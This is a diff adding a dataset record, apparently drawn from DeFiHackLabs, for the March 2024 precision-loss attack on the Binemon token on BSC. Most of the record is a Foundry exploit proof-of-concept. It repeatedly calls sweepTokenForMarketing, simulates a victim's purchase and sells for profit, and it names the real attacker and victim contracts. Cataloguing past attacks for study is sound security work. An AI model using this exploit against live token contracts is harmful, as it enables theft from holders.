@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240311_binemon",
+  "slug": "binemon_precissionloss",
+  "vuln_type": "precission-loss",
+  "protocol_name": "Binemon",
+  "attack_date": "2024-03-11",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Binemon - precission-loss - Lost: ~0.2 BNB - Lost: ~0.2 BNB",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\n// @KeyInfo - Total Lost : ~0.2 $BNB\n// Attacker : https://bscscan.com/address/0x835b45d38cbdccf99e609436ff38e31ac05bc502\n// Attack Contract : https://bscscan.com/address/0x132e1ea5db918dae00eef685b845c409a83dfa82\n// Vulnerable Contract : https://bscscan.com/address/0xe56842ed550ff2794f010738554db45e60730371\n// Attack Tx : https://app.blocksec.com/explorer/tx/bsc/0x1999bb5c11a8d8bfa7620fc5cc37f5bc59c1a99d7a9250a8d6076c93bbdbeb5f\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ninterface IBIN_WBNB {}\n\ninterface IBIN is IERC20 {\n    function sweepTokenForMarketing() external;\n}\n\ncontract ContractTest is Test {\n    IBIN BIN = IBIN(address(0xe56842Ed550Ff2794F010738554db45E60730371));\n    IERC20 WBNB = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    IPancakeRouter Router = IPancakeRouter(payable(0x10ED43C718714eb63d5aA57B78B54704E256024E));\n\n    address otherUser = 0xAb7BF20f8Ebbb286644b2C57ea448F27ef0598d4;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 36_864_395 - 1);\n        vm.label(address(Router), \"Router\");\n        vm.label(address(BIN), \"BIN\");\n        vm.label(address(WBNB), \"WBNB\");\n    }\n\n    function testExploit() public {\n        WBNB.approve(address(Router), type(uint256).max);\n        BIN.approve(address(Router), type(uint256).max);\n        deal(address(WBNB), address(this), 1 ether);\n        deal(address(WBNB), address(otherUser), 10 ether);\n        emit log_named_decimal_uint(\"Attacker WBNB balance before attack:\", WBNB.balanceOf(address(this)), 18);\n        while (BIN.balanceOf(address(BIN)) > 1_000_000_000_000_000_000_000_000) {\n            BIN.sweepTokenForMarketing();\n        }\n        WBNBTOTOKEN();\n\n        // Wait for other users to buy in\n        vm.startPrank(address(otherUser));\n        WBNB.approve(address(Router), type(uint256).max);\n        address[] memory path = new address[](2);\n        path[0] = address(WBNB);\n        path[1] = address(BIN);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            WBNB.balanceOf(address(otherUser)), 0, path, address(otherUser), block.timestamp\n        );\n        vm.stopPrank();\n\n        TOKENTOWBNB();\n        emit log_named_decimal_uint(\"Attacker WBNB balance before attack:\", WBNB.balanceOf(address(this)), 18);\n    }\n\n    function TOKENTOWBNB() internal {\n        address[] memory path = new address[](2);\n        path[0] = address(BIN);\n        path[1] = address(WBNB);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            BIN.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n\n    function WBNBTOTOKEN() internal {\n        address[] memory path = new address[](2);\n        path[0] = address(WBNB);\n        path[1] = address(BIN);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            WBNB.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n\n    fallback() external payable {}\n    receive() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-03/Binemon_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~0.2 BNB"
+  }
+}
